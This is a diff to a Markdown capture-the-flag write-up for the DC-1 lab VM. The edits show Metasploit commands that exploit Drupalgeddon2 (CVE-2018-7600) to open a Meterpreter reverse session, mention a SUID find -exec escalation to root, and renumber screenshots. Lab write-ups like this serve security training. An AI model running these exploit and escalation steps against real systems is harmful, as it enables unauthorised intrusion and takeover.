@@ -90,14 +90,24 @@ Drupal 7 is vulnerable to **Drupalgeddon2 (CVE-2018-7600)** — a remote code ex
 msfconsole -q
 search drupal
 use exploit/unix/webapp/drupal_drupalgeddon2
-set RHOSTS 10.0.2.3
-set LHOST 10.0.2.15
-exploit
 ```
 
 ![Searching Drupal modules in Metasploit](screenshots/09-msf-search-drupal.png)
 
-The exploit succeeded and returned a **Meterpreter session** running as the web-server user (`www-data`).
+I reviewed the module options, set the target and my listener, then ran it:
+
+```bash
+options
+set RHOSTS 10.0.2.3
+set LHOST 10.0.2.15
+run
+```
+
+![Module options](screenshots/10-msf-options.png)
+
+The exploit succeeded — `Meterpreter session 1 opened (10.0.2.15 → 10.0.2.3)` — running as the web-server user (`www-data`).
+
+![Exploit launched, Meterpreter session opened](screenshots/11-msf-exploit-session.png)
 
 ---
 
@@ -112,7 +122,8 @@ uname -a
 # Linux DC-1 3.2.0-6-486 #1 Debian 3.2.102-1 i686 GNU/Linux
 ```
 
-![Shell + uname](screenshots/10-shell-uname.png)
+![Meterpreter shell](screenshots/12-shell.png)
+![uname -a](screenshots/13-uname.png)
 
 ---
 
@@ -132,8 +143,8 @@ whoami
 # root
 ```
 
-![SUID binaries](screenshots/11-suid-find.png)
-![Root via find -exec](screenshots/12-root-shell.png)
+![SUID binaries](screenshots/14-suid-find.png)
+![Root via find -exec](screenshots/15-root-shell.png)
 
 ---
 
@@ -151,7 +162,7 @@ cat thefinalflag.txt
 > Well done!!!!
 > Hopefully you've enjoyed this and learned some new skills.
 
-![Final flag](screenshots/13-final-flag.png)
+![Final flag](screenshots/16-final-flag.png)
 
 ---
 
